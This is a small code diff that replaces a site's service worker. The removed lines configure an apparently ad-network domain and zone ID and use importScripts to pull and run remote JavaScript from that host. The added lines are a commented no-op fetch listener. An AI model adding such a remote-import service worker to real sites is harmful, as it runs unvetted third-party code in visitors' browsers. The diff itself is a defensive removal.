@@ -1,6 +1,6 @@
-self.options = {
-    "domain": "5gvci.com",
-    "zoneId": 11527980
-}
-self.lary = ""
-importScripts('https://5gvci.com/act/files/service-worker.min.js?r=sw')
+// Benign service worker - no external imports, does not intercept any API requests.
+// All fetch requests pass through to the network directly.
+self.addEventListener('fetch', (event) => {
+  // Let all requests go straight to the network; no interception, no caching of API calls.
+  return;
+});
